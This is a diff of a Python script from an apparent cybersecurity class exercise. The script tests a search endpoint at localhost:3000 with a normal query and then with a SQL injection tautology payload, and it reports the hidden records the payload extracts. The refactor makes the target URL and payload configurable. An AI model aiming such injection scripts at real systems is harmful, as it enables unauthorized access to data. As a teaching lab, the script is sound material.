@@ -4,82 +4,101 @@
 # Materia: Ciberseguridad - Actividad 3 (TechLoop)
 # ====================================================================
 
-import requests
-import json
+import argparse
+import sys
 import time
 
-URL_BASE = "http://localhost:3000/api/productos/buscar"
+import requests
+
+DEFAULT_PAYLOAD = "1' OR '1'='1' -- "
+
 
 def encabezado(texto):
     print("\n" + "=" * 70)
     print(f" {texto}")
     print("=" * 70)
 
-def prueba_busqueda_legitima():
-    encabezado("1. PETICIÓN LEGÍTIMA: Búsqueda de 'iPhone'")
-    parametros_legitimos = {"busqueda": "iPhone 13 Pro Max"}
-    
-    try:
-      inicio = time.time()
-      respuesta = requests.get(URL_BASE, params=parametros_legitimos)
-      latencia = round((time.time() - inicio) * 1000, 2)
 
-      print(f"URL consultada: {respuesta.url}")
-      print(f"Código HTTP recibido: {respuesta.status_code}")
-      print(f"Tiempo de respuesta: {latencia} ms")
-      
-      datos = respuesta.json()
-      print(f"Total de productos devueltos: {datos.get('total_resultados')}")
-      print("\nProductos recibidos:")
-      for item in datos.get("productos", []):
-          print(f"  - [{item.get('id')}] {item.get('nombre')} | Precio: ${item.get('precio')} | Oculto: {item.get('oculto')}")
-          
-    except Exception as error:
-      print(f"❌ Error al conectar con el servidor: {error}")
-      print("Asegúrate de que 'node servidor.js' esté corriendo en localhost:3000.")
+def consultar(sesion, url, termino):
+    inicio = time.time()
+    respuesta = sesion.get(url, params={"busqueda": termino}, timeout=10)
+    latencia = round((time.time() - inicio) * 1000, 2)
+    respuesta.raise_for_status()
+    return respuesta.json(), latencia, respuesta.url
 
-def prueba_inyeccion_sql():
+
+def prueba_busqueda_legitima(sesion, url):
+    encabezado("1. PETICIÓN LEGÍTIMA: Búsqueda parcial de 'iPhone'")
+    datos, latencia, url_final = consultar(sesion, url, "iPhone")
+    productos = datos.get("productos", [])
+    ocultos = [p for p in productos if p.get("oculto") == 1]
+
+    print(f"URL consultada: {url_final}")
+    print(f"Código HTTP recibido: 200")
+    print(f"Tiempo de respuesta: {latencia} ms")
+    print(f"Total de productos devueltos: {datos.get('total_resultados')}")
+    for item in productos:
+        print(f"  - [{item.get('id')}] {item.get('nombre')} | ${item.get('precio')}")
+
+    correcto = len(productos) > 0 and not ocultos
+    print(f"\nResultado: {'OK' if correcto else 'FALLO'} "
+          f"(públicos={len(productos)}, ocultos={len(ocultos)})")
+    return correcto
+
+
+def prueba_inyeccion_sql(sesion, url, payload):
     encabezado("2. PETICIÓN MALICIOSA: Inyección SQL (Tautología)")
-    # Carga útil exacta descrita en el PDF: 1' OR '1'='1
-    inyeccion_tautologia = "1' OR '1'='1"
-    parametros_maliciosos = {"busqueda": inyeccion_tautologia}
-    
+    datos, latencia, url_final = consultar(sesion, url, payload)
+    productos = datos.get("productos", [])
+    ocultos = [p for p in productos if p.get("oculto") == 1]
+
+    print(f"URL consultada: {url_final}")
+    print(f"Código HTTP recibido: 200")
+    print(f"Tiempo de respuesta: {latencia} ms")
+    print(f"Consulta ejecutada en servidor: {datos.get('consulta_ejecutada')}")
+    print(f"\nTOTAL DE REGISTROS EXTRAÍDOS: {datos.get('total_resultados')}")
+
+    for item in productos:
+        marca = "OCULTO/FILTRADO" if item.get("oculto") == 1 else "PÚBLICO"
+        print(f"  [{marca}] [{item.get('id')}] {item.get('nombre')} (${item.get('precio')})")
+
+    correcto = len(ocultos) > 0
+    print("-" * 70)
+    if correcto:
+        print("🚨 ¡VULNERABILIDAD DEMOSTRADA CON ÉXITO!")
+        print(f"Se extrajeron {len(ocultos)} registros ocultos confidenciales.")
+    else:
+        print("⚠️ No se extrajeron registros ocultos. Revisa la carga útil o la BD.")
+    return correcto
+
+
+def main():
+    parser = argparse.ArgumentParser(description="PR-SQL-01: inyección SQL en TechLoop")
+    parser.add_argument("--url", default="http://localhost:3000", help="URL base del servidor")
+    parser.add_argument("--payload", default=DEFAULT_PAYLOAD, help="Carga útil de tautología")
+    argumentos = parser.parse_args()
+
+    url = f"{argumentos.url.rstrip('/')}/api/productos/buscar"
+    sesion = requests.Session()
+
     try:
-      inicio = time.time()
-      respuesta = requests.get(URL_BASE, params=parametros_maliciosos)
-      latencia = round((time.time() - inicio) * 1000, 2)
-
-      print(f"URL consultada: {respuesta.url}")
-      print(f"Código HTTP recibido: {respuesta.status_code}")
-      print(f"Tiempo de respuesta: {latencia} ms")
-      
-      datos = respuesta.json()
-      productos_obtenidos = datos.get("productos", [])
-      total = datos.get("total_resultados", len(productos_obtenidos))
-
-      print(f"Consulta ejecutada en servidor: {datos.get('consulta_ejecutada')}")
-      print(f"\n🚨 TOTAL DE REGISTROS EXTRAÍDOS: {total}")
-      
-      productos_ocultos_filtrados = []
-      print("\nDesglose de productos:")
-      for item in productos_obtenidos:
-          es_oculto = item.get("oculto") == 1
-          marca = "🔴 [OCULTO/FILTRADO]" if es_oculto else "🟢 [PÚBLICO]"
-          print(f"  {marca} [{item.get('id')}] {item.get('nombre')} (${item.get('precio')})")
-          if es_oculto:
-              productos_ocultos_filtrados.append(item)
-
-      print("-" * 70)
-      if len(productos_ocultos_filtrados) > 0:
-          print(f"✅ ¡VULNERABILIDAD DEMOSTRADA CON ÉXITO!")
-          print(f"Se lograron extraer {len(productos_ocultos_filtrados)} registros ocultos confidenciales que no debían ser visibles.")
-      else:
-          print("⚠️ No se extrajeron registros ocultos. Verifica la configuración de la BD.")
-          
+        legitima = prueba_busqueda_legitima(sesion, url)
     except Exception as error:
-      print(f"❌ Error al conectar con el servidor: {error}")
+        print(f"❌ Error en búsqueda legítima: {error}")
+        return 1
+
+    try:
+        inyeccion = prueba_inyeccion_sql(sesion, url, argumentos.payload)
+    except Exception as error:
+        print(f"❌ Error en inyección SQL: {error}")
+        return 1
+
+    print("\n" + "=" * 70)
+    print(f"RESUMEN PR-SQL-01: legítima={'PASS' if legitima else 'FAIL'} · "
+          f"inyección={'PASS' if inyeccion else 'FAIL'}")
+    print("=" * 70)
+    return 0 if legitima and inyeccion else 1
+
 
 if __name__ == "__main__":
-    print("Iniciando prueba automatizada de Inyección SQL...")
-    prueba_busqueda_legitima()
-    prueba_inyeccion_sql()
+    sys.exit(main())
